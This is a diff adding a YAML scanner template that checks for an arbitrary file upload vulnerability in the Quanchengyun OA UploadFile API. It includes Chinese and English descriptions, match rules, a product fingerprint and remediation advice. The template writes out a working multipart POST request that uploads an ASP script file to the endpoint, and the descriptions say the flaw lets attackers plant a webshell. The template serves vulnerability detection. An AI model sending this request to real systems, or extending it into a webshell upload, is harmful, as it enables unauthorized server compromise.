@@ -1,0 +1,89 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0118
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /OA/api/2.0/Common/AttachFile/UploadFile
+    Headers: |-
+      Accept-Ldwk: bG91ZG9uZ3dlbmt1
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryNe8DcVuv1vEUWDaR
+    PostData: |-
+      ------WebKitFormBoundaryNe8DcVuv1vEUWDaR
+      Content-Disposition: form-data; name="upload";filename="123.Asp"
+
+      <% response.write("hello,world") %>
+      ------WebKitFormBoundaryNe8DcVuv1vEUWDaR--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: ""
+    Condition: contains_any
+    Content: |-
+      200
+      201
+      202
+      204
+      302
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 123.Asp
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 45
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "8.8"
+Fingerprint: ""
+Lang:
+  - asp
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 全程云OA接口UploadFile存在任意文件上传漏洞
+    Description: |-
+      全程云OA接口UploadFile存在任意文件上传漏洞。该漏洞允许攻击者上传webshell木马获取服务器权限。
+      上传请求里带的文件名是 `123.Asp`，**且**返回成功状态、响应体回显该文件名 → 判定服务端接受了这次上传（多数上传接口成功时返回文件路径/URL，其中含文件名）。
+      本模版只证明「文件被接受」，**不等于可执行**——要证明 getshell 需要再访问上传后的路径（第二步），而语料里没有给出该路径，故未生成；若目标把请求体原样回显（表单回显页），会误报，请人工复核。
+    Solution: 上传接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；上传文件重命名（不保留用户文件名）、存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给 PHP）。
+    AffectedProducts: 指纹：body="images/yipeoplehover.png"
+  en:
+    Name: Quanchengyun OA UploadFile Interface Arbitrary File Upload Vulnerability
+    Description: |-
+      The Quanchengyun OA UploadFile interface has an arbitrary file upload vulnerability. This vulnerability allows an attacker to upload a webshell trojan to obtain server privileges.
+      The filename carried in the upload request is `123.Asp`, **and** the response returns a success status with that filename echoed in the response body → the server is judged to have accepted this upload (most upload interfaces return a file path/URL containing the filename on success).
+      This template only proves that "the file was accepted", which **does not mean it is executable** — proving getshell requires accessing the uploaded path afterwards (a second step), and the corpus does not provide that path, so it was not generated; if the target echoes the request body verbatim (a form echo page), this will produce a false positive, so please review manually.
+    Solution: Upload interfaces must enforce authentication and dual validation of whitelisted extensions plus Content-Type; rename uploaded files (do not keep user-supplied filenames) and store them outside the web root; disable script parsing in upload directories (e.g., Nginx `location ^~ /uploads { }` does not forward to PHP).
+    AffectedProducts: 'Fingerprint: body="images/yipeoplehover.png"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://mp.weixin.qq.com/s/T4kFVsKphUd6OYRYMyMUtg
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
